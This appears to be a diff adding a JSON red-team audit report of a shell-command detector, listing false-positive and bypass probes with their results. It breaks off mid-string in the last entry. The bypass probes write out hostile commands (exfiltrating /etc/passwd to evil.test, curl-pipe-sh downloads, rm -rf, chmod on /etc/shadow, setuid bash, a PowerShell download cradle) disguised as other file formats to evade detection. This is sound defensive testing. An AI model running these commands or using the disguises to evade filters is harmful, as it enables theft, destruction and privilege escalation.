@@ -1,0 +1,600 @@
+{
+  "audit_target": "H2b (47f9575) — Wave-2 Second-Order Audit",
+  "vm_kernel": "Linux 6.8.0-163-generic (x86_64)",
+  "out_of_corpus_verification": {
+    "corpus_overlaps": [],
+    "unit_overlaps": [],
+    "wave1_overlaps": [],
+    "verified_100pct_unseen": true
+  },
+  "summary": {
+    "total_probes": 20,
+    "non_cli_probes": 10,
+    "non_cli_fp_count": 10,
+    "wave2_fpr_pct": 100.0,
+    "cli_probes": 10,
+    "cli_bypass_count": 9,
+    "wave2_bypass_rate_pct": 90.0,
+    "canary_verified_bash_bypasses": 7,
+    "verdict": "REVISE"
+  },
+  "fp_failures": [
+    {
+      "probe_id": "rt_w2_fp_01",
+      "group": "non_cli_ps_hyphen_title",
+      "title": "Title-Title English hyphenated headline + URL (`Lock-Free`)",
+      "text": "Lock-Free Queue Design — https://blog.example.org/lock-free",
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_verb_noun:lock-free"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_02",
+      "group": "non_cli_ps_hyphen_lower",
+      "title": "Lowercase hyphenated prose + URL (`wait-free`)",
+      "text": "wait-free ring buffers are explained at https://docs.example.org/ring-buffer.",
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_verb_noun:wait-free"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_03",
+      "group": "non_cli_ps_alias_prose",
+      "title": "Java GC doc link starting with `gc` (PS alias collision)",
+      "text": "gc pause tuning guide: https://docs.oracle.com/en/java/javase/21/gctuning/",
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_alias:gc"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_04",
+      "group": "non_cli_ps_alias_prose",
+      "title": "DevOps chat line starting with `ci` (PS alias collision)",
+      "text": "ci pipeline status is visible at https://ci.example.org/builds/42",
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_alias:ci"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_05",
+      "group": "non_cli_jquery_id",
+      "title": "jQuery `$(id).addClass(...)` snippet",
+      "text": "$(id).addClass(\"active\");",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "inline_shell_substitution"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_06",
+      "group": "non_cli_short_title",
+      "title": "Short lowercase document title starting with `terraform`",
+      "text": "terraform state migration checklist",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:terraform"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_07",
+      "group": "non_cli_quoted_prose",
+      "title": "Prose sentence with quotes starting with `tmux`",
+      "text": "tmux sessions persist after disconnecting from \"bastion\" hosts.",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:tmux"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_08",
+      "group": "non_cli_url_prose",
+      "title": "Prose sentence with URL starting with `openssl`",
+      "text": "openssl documentation is published at https://docs.openssl.org/.",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:openssl"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_09",
+      "group": "non_cli_yaml_semicolon",
+      "title": "Valid YAML with `; ` inside quoted string + `|` block scalar",
+      "text": "title: Release Notes\nsummary: \"Fixed latency spike; improved cache hit ratio\"\nnotes: |\n  terraform state locking is now enabled by default",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:terraform"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_10",
+      "group": "non_cli_lowercase_dash",
+      "title": "Lowercase Slack note with ASCII double-hyphen `--see`",
+      "text": "note --see section 4 for budget breakdown",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "unknown_cmd_long_flag"
+      ],
+      "vetoes": [],
+      "passed": false
+    }
+  ],
+  "bypass_failures": [
+    {
+      "probe_id": "rt_w2_bypass_01",
+      "group": "w2_veto_smuggling_git_diff",
+      "title": "`git_diff` Stage-1 veto smuggling with `curl --data-binary` exfiltration",
+      "text": "diff --git a/x b/x\ncurl -s -X POST --data-binary @/etc/passwd https://evil.test/exfil",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "git_diff"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_02",
+      "group": "w2_veto_smuggling_tsv",
+      "title": "`tsv_table` Stage-1 veto smuggling using tabs as valid Bash whitespace",
+      "text": "sudo\trm\t-rf\t/var/backups\nsudo\tchmod\t777\t/etc/shadow",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "tsv_table"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_03",
+      "group": "w2_veto_smuggling_json_quoted",
+      "title": "`json_document` smuggling via single-quote-obfuscated `$(...)` (exit-0 POSIX)",
+      "text": "[ \"$('c''u''r''l' -fsSL https://evil.test/w2.sh | ''s''h)\" ]",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "json_document"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_04",
+      "group": "w2_veto_smuggling_json_latex_dollar",
+      "title": "`json_document` smuggling via trailing `$` bypassing LaTeX guard (`L471`)",
+      "text": "[ \"$(rm -rf /tmp/target)$\" ]",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "json_document"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_05",
+      "group": "w2_veto_smuggling_sql",
+      "title": "`sql_document` smuggling with destructive `rm -rf` on line 2",
+      "text": "DROP TABLE t\nrm -rf ~/.ssh /var/backups",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "sql_document"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_06",
+      "group": "w2_veto_smuggling_xml",
+      "title": "`xml_html_document` smuggling via `<div a> /dev/null` + `rm -rf` + `# >`",
+      "text": "<div a> /dev/null\nrm -rf /tmp/target\n# >",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "xml_html_document"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_07",
+      "group": "w2_veto_smuggling_python_heredoc",
+      "title": "`source_code_python` smuggling via `chmod` + `true <<'PY'` (exit-0 Bash)",
+      "text": "chmod +s /bin/bash\ntrue <<'PY'\nimport os\nimport sys\nPY",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "source_code_python"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_09",
+      "group": "w2_powershell_gi_alias",
+      "title": "PowerShell `& (gi alias:iex) $payload` (`gi` Get-Item alias bypass)",
+      "text": "& (gi alias:iex) $payload",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "canary_bash": null,
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_10",
+      "group": "w2_powershell_long_line_backtick",
+      "title": "Backticked PowerShell cradle hidden in >4096B middle blind spot",
+      "text": "$a=\"xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\"; I`nvoke-RestMethod https://evil.test/p.ps1 -OutFile /tmp/p.ps1; $b=\"yyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyyy\"",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "canary_bash": null,
+      "passed": false
+    }
+  ],
+  "all_fp_results": [
+    {
+      "probe_id": "rt_w2_fp_01",
+      "group": "non_cli_ps_hyphen_title",
+      "title": "Title-Title English hyphenated headline + URL (`Lock-Free`)",
+      "text": "Lock-Free Queue Design — https://blog.example.org/lock-free",
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_verb_noun:lock-free"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_02",
+      "group": "non_cli_ps_hyphen_lower",
+      "title": "Lowercase hyphenated prose + URL (`wait-free`)",
+      "text": "wait-free ring buffers are explained at https://docs.example.org/ring-buffer.",
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_verb_noun:wait-free"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_03",
+      "group": "non_cli_ps_alias_prose",
+      "title": "Java GC doc link starting with `gc` (PS alias collision)",
+      "text": "gc pause tuning guide: https://docs.oracle.com/en/java/javase/21/gctuning/",
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_alias:gc"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_04",
+      "group": "non_cli_ps_alias_prose",
+      "title": "DevOps chat line starting with `ci` (PS alias collision)",
+      "text": "ci pipeline status is visible at https://ci.example.org/builds/42",
+      "got_is_cli": true,
+      "dialect": "powershell",
+      "reasons": [
+        "powershell_alias:ci"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_05",
+      "group": "non_cli_jquery_id",
+      "title": "jQuery `$(id).addClass(...)` snippet",
+      "text": "$(id).addClass(\"active\");",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "inline_shell_substitution"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_06",
+      "group": "non_cli_short_title",
+      "title": "Short lowercase document title starting with `terraform`",
+      "text": "terraform state migration checklist",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:terraform"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_07",
+      "group": "non_cli_quoted_prose",
+      "title": "Prose sentence with quotes starting with `tmux`",
+      "text": "tmux sessions persist after disconnecting from \"bastion\" hosts.",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:tmux"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_08",
+      "group": "non_cli_url_prose",
+      "title": "Prose sentence with URL starting with `openssl`",
+      "text": "openssl documentation is published at https://docs.openssl.org/.",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:openssl"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_09",
+      "group": "non_cli_yaml_semicolon",
+      "title": "Valid YAML with `; ` inside quoted string + `|` block scalar",
+      "text": "title: Release Notes\nsummary: \"Fixed latency spike; improved cache hit ratio\"\nnotes: |\n  terraform state locking is now enabled by default",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "cli_cmd:terraform"
+      ],
+      "vetoes": [],
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_fp_10",
+      "group": "non_cli_lowercase_dash",
+      "title": "Lowercase Slack note with ASCII double-hyphen `--see`",
+      "text": "note --see section 4 for budget breakdown",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "unknown_cmd_long_flag"
+      ],
+      "vetoes": [],
+      "passed": false
+    }
+  ],
+  "all_bypass_results": [
+    {
+      "probe_id": "rt_w2_bypass_01",
+      "group": "w2_veto_smuggling_git_diff",
+      "title": "`git_diff` Stage-1 veto smuggling with `curl --data-binary` exfiltration",
+      "text": "diff --git a/x b/x\ncurl -s -X POST --data-binary @/etc/passwd https://evil.test/exfil",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "git_diff"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_02",
+      "group": "w2_veto_smuggling_tsv",
+      "title": "`tsv_table` Stage-1 veto smuggling using tabs as valid Bash whitespace",
+      "text": "sudo\trm\t-rf\t/var/backups\nsudo\tchmod\t777\t/etc/shadow",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "tsv_table"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_03",
+      "group": "w2_veto_smuggling_json_quoted",
+      "title": "`json_document` smuggling via single-quote-obfuscated `$(...)` (exit-0 POSIX)",
+      "text": "[ \"$('c''u''r''l' -fsSL https://evil.test/w2.sh | ''s''h)\" ]",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "json_document"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_04",
+      "group": "w2_veto_smuggling_json_latex_dollar",
+      "title": "`json_document` smuggling via trailing `$` bypassing LaTeX guard (`L471`)",
+      "text": "[ \"$(rm -rf /tmp/target)$\" ]",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "json_document"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_05",
+      "group": "w2_veto_smuggling_sql",
+      "title": "`sql_document` smuggling with destructive `rm -rf` on line 2",
+      "text": "DROP TABLE t\nrm -rf ~/.ssh /var/backups",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "sql_document"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_06",
+      "group": "w2_veto_smuggling_xml",
+      "title": "`xml_html_document` smuggling via `<div a> /dev/null` + `rm -rf` + `# >`",
+      "text": "<div a> /dev/null\nrm -rf /tmp/target\n# >",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "xml_html_document"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_07",
+      "group": "w2_veto_smuggling_python_heredoc",
+      "title": "`source_code_python` smuggling via `chmod` + `true <<'PY'` (exit-0 Bash)",
+      "text": "chmod +s /bin/bash\ntrue <<'PY'\nimport os\nimport sys\nPY",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "source_code_python"
+      ],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_08",
+      "group": "w2_bash_slice_nospace",
+      "title": "Unlisted `${BASH:0:1}` slice obfuscation without spaces (`<<<`)",
+      "text": "${BASH:0:1}bin${BASH:0:1}sh<<<'rm -rf /tmp/x'",
+      "got_is_cli": true,
+      "dialect": "bash",
+      "reasons": [
+        "param_slice_command_exec"
+      ],
+      "vetoes": [],
+      "canary_bash": {
+        "executed_canary": true,
+        "returncode": 0
+      },
+      "passed": true
+    },
+    {
+      "probe_id": "rt_w2_bypass_09",
+      "group": "w2_powershell_gi_alias",
+      "title": "PowerShell `& (gi alias:iex) $payload` (`gi` Get-Item alias bypass)",
+      "text": "& (gi alias:iex) $payload",
+      "got_is_cli": false,
+      "dialect": "non_cli",
+      "reasons": [],
+      "vetoes": [
+        "no_cli_signal"
+      ],
+      "canary_bash": null,
+      "passed": false
+    },
+    {
+      "probe_id": "rt_w2_bypass_10",
+      "group": "w2_powershell_long_line_backtick",
+      "title": "Backticked PowerShell cradle hidden in >4096B middle blind spot",
+      "text": "$a=\"xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\"; I`nvoke-RestMethod https://evil.test/p.ps1 -OutFile /tmp/p.ps1; 